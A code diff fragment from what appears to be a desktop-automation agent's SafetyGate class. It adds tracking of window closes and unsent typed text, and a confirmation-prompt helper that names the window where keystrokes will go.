+        self._floor_bar_pending.discard(id(cmd))
+        self._floor_find_pending.discard(id(cmd))
         if v.action == "confirm" and self.live:
             ok = False
             if self.confirm is not None:
@@ -3630,6 +6421,11 @@ class SafetyGate:
             else:
                 v.action, v.reason = "deny", v.reason + " (not confirmed)"
         if v.action != "deny":
+            if self.profile == GATE_FLOOR:
+                if self.closes(cmd):
+                    self._floor_closed += 1  # a second close in the task asks (_floor_close)
+                self._floor_track_bar(cmd, line_app)
+                self._floor_track_unsent(cmd)
             if self._may_type(cmd):
                 self.typed_in_task = True  # a cmd+w after it may lose that text: it asks again
             if cmd.verb == "hold":
@@ -3643,8 +6439,16 @@ class SafetyGate:
         return v
 
 
+def confirm_prompt(cmd: Command, verdict: Verdict) -> str:
+    """The terminal's `[y/N]` line. A line bound to its planned window
+    (public #3172) also says where its keys will go: `... into Notepad,
+    Untitled - Notepad`."""
+    into = f" into {verdict.into}" if verdict.into else ""
+    return f"\n[confirm] {describe_command(cmd)}{into}  ({verdict.reason}). Run it? [y/N] "
+
+
 async def terminal_confirm(cmd: Command, verdict: Verdict) -> bool:
-    prompt = f"\n[confirm] {describe_command(cmd)}  ({verdict.reason}). Run it? [y/N] "
+    prompt = confirm_prompt(cmd, verdict)
     try:
         async with asyncio.timeout(60):
             # Keys typed before the prompt opened are discarded; a failed
